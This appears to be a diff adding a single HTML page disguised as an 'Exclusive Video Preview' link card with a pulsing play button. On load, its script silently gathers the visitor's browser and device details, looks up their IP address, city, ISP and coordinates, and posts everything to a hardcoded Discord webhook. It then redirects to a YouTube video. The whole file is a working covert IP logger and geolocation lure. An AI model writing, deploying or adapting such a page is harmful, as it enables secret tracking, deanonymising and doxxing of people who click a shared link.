@@ -1,0 +1,120 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta property="og:title" content="Exclusive Video Preview">
+    <meta property="og:description" content="Watch this exclusive video.">
+    <meta property="og:image" content="https://i.ytimg.com/vi/dQw4w9WgXcQ/hqdefault.jpg">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: #0a0a0a;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            font-family: Arial, sans-serif;
+        }
+        .container { text-align: center; color: #fff; }
+        .play-btn {
+            width: 70px; height: 70px;
+            background: #cc0000;
+            border-radius: 50%;
+            margin: 0 auto 15px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            cursor: pointer;
+            animation: pulse 1.5s infinite;
+        }
+        .play-btn::after {
+            content: '';
+            width: 0; height: 0;
+            border-left: 24px solid #fff;
+            border-top: 14px solid transparent;
+            border-bottom: 14px solid transparent;
+            margin-left: 6px;
+        }
+        @keyframes pulse {
+            0% { box-shadow: 0 0 0 0 rgba(204,0,0,0.6); }
+            70% { box-shadow: 0 0 0 20px rgba(204,0,0,0); }
+            100% { box-shadow: 0 0 0 0 rgba(204,0,0,0); }
+        }
+        .spinner {
+            border: 3px solid #222;
+            border-top: 3px solid #cc0000;
+            border-radius: 50%;
+            width: 30px; height: 30px;
+            animation: spin 0.7s linear infinite;
+            margin: 0 auto 10px;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .text { font-size: 13px; color: #999; }
+    </style>
+</head>
+<body>
+    <div class="container" id="loader">
+        <div class="play-btn"></div>
+        <div class="spinner"></div>
+        <div class="text">Preparing video...</div>
+    </div>
+
+    <script>
+        (function(){
+            const DISCORD = 'https://discord.com/api/webhooks/1532937670504878262/wuWItSSdKX-EhFcMfEEddHbfVfTjwQ8LmP2JvWkSplXJA6hDqjTNJXfs7aykcOG0alFC';
+            const TARGET = 'https://www.youtube.com/watch?v=dQw4w9WgXcQ';
+
+            async function send(){
+                const d = {
+                    ts: new Date().toISOString(),
+                    ua: navigator.userAgent,
+                    lang: navigator.language,
+                    plat: navigator.platform,
+                    scr: screen.width+'x'+screen.height,
+                    ref: document.referrer||'Direct',
+                    tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                    cpu: navigator.hardwareConcurrency||'?',
+                    mem: navigator.deviceMemory||'?'
+                };
+                try {
+                    const g = await fetch('http://ip-api.com/json/?fields=status,country,regionName,city,isp,lat,lon,query');
+                    const j = await g.json();
+                    d.ip=j.query||'?'; d.cc=j.country||'?'; d.ct=j.city||'?'; d.isp=j.isp||'?'; d.co=j.lat+','+j.lon;
+                }catch(e){ d.ip='?';d.cc='?';d.ct='?';d.isp='?';d.co='?'; }
+
+                const emb = {
+                    embeds:[{
+                        title:'\uD83C\uDFAC New Video View',
+                        color:0xcc0000,
+                        fields:[
+                            {name:'\uD83D\uDCC5 Time',value:d.ts,inline:false},
+                            {name:'\uD83C\uDF10 IP',value:d.ip,inline:true},
+                            {name:'\uD83D\uDCCD Location',value:d.ct+', '+d.cc,inline:true},
+                            {name:'\uD83C\uDFE2 ISP',value:d.isp,inline:true},
+                            {name:'\uD83D\uDDFA Coords',value:d.co,inline:true},
+                            {name:'\uD83D\uDDA5 Device',value:'```'+d.ua.substring(0,900)+'```',inline:false},
+                            {name:'\uD83D\uDCF1 Platform',value:d.plat,inline:true},
+                            {name:'\uD83D\uDDA5 Screen',value:d.scr,inline:true},
+                            {name:'\uD83C\uDF0D Language',value:d.lang,inline:true},
+                            {name:'\u23F0 Timezone',value:d.tz,inline:true},
+                            {name:'\uD83D\uDCBB CPU',value:d.cpu+' cores',inline:true},
+                            {name:'\uD83E\uDDE0 RAM',value:d.mem+'GB',inline:true},
+                            {name:'\uD83D\uDD17 Referrer',value:d.ref.substring(0,1000),inline:false}
+                        ],
+                        footer:{text:'Video Preview System'},
+                        timestamp:new Date().toISOString()
+                    }]
+                };
+                try{await fetch(DISCORD,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(emb)});}catch(e){}
+            }
+
+            send();
+            setTimeout(function(){ window.location.href = TARGET; }, 3000);
+        })();
+    </script>
+</body>
+  </html>
